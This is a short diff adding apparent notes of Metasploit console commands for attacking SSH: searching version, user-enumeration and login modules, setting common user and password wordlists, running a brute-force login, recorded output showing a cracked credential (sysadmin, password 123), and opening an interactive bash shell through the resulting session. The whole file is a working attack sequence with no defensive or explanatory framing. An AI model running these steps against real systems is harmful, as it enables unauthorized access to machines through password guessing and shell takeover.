@@ -1,0 +1,11 @@
+msf>search ssh_version
+msf>search ssh_enumusers
+
+msf>search ssh_login
+msf>set USER_FILE /usr/share/metasploit-framework/data/wordlists/common_users.txt
+msf>set PASS_FILE /usr/share/metasploit-framework/data/wordlists/common_passwords.txt
+msf>run
+Terminal Output:Username:sysadmin, password:123
+msf>sessions //Show sessions
+msf>sessions 1 //Use session 1
+msf> /bin/bash -i //Try to open a bash session
